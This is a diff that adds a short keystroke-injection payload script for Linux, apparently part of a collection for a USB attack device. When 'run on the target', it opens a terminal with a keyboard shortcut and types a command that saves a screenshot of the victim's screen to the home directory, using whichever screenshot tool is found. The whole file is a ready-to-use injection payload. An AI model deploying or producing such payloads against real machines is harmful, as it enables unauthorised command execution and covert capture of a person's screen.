@@ -1,0 +1,9 @@
+REM TITLE: Takes a screenshot with gnome-screenshot, scrot or ImageMagick (first one found)
+REM OS: Linux
+REM RISK: low - no lasting change
+REM REQUIRES: Linux terminal, gnome-screenshot or scrot
+REM USAGE: arm + run on the target
+DELAY 500
+CTRL ALT t
+DELAY 1000
+STRINGLN sh -c "gnome-screenshot -f ~/loki-$(date +%s).png 2>/dev/null || scrot ~/loki-$(date +%s).png 2>/dev/null || import -window root ~/loki-screenshot.png"
